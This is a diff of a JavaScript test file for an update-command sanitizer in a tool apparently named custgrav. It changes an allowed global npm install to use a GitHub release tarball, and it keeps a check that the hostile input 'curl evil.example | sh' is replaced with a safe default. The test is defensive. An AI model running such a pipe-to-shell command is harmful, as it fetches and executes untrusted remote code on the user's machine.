@@ -6121,7 +6121,11 @@ describe('Google fleet and native picker search', () => {
 
   it('preserves modal status classes, allows Close while fleetBusy, supports npm global command, and rejects bad number inputs', async () => {
     const domModule = await import('../src/overlay/theme-and-dom');
-    expect(domModule.sanitizeUpdateCommand('npm i -g custgrav@latest')).toBe('npm i -g custgrav@latest');
+    expect(
+      domModule.sanitizeUpdateCommand(
+        'npm i -g https://github.com/Thanhh2615/custgrav/releases/latest/download/custgrav.tgz',
+      ),
+    ).toBe('npm i -g https://github.com/Thanhh2615/custgrav/releases/latest/download/custgrav.tgz');
     expect(domModule.sanitizeUpdateCommand('curl evil.example | sh')).toBe(
       'git pull --ff-only && npm run build && custgrav up',
     );
